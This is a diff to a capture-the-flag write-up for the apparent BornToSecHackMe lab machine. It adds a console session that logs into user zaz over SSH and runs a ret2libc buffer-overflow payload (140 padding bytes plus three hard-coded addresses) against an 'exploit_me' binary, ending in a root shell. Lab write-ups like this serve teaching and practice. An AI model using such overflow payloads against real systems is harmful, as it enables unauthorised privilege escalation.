@@ -94,5 +94,18 @@ adduser zaz
 Looks like someone accidentally entered the password for _zaz_ twice. Now we can log into _zaz_ and exploit the binary there.
 
 ```console
-kali@kali:root$ 
+kali@kali:root$ ssh zaz@192.168.178.62
+        ____                _______    _____
+       |  _ \              |__   __|  / ____|
+       | |_) | ___  _ __ _ __ | | ___| (___   ___  ___
+       |  _ < / _ \| '__| '_ \| |/ _ \\___ \ / _ \/ __|
+       | |_) | (_) | |  | | | | | (_) |___) |  __/ (__
+       |____/ \___/|_|  |_| |_|_|\___/_____/ \___|\___|
+
+                       Good luck & Have fun
+zaz@192.168.178.62's password:
+zaz@BornToSecHackMe:~$ ./exploit_me `python -c 'print("A"*140 + "\x60\xb0\xe6\xb7" + "\xe0\xeb\xe5\xb7" + "\x58\xcc\xf8\xb7")'`
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA`�����X��
+# whoami
+root
 ```
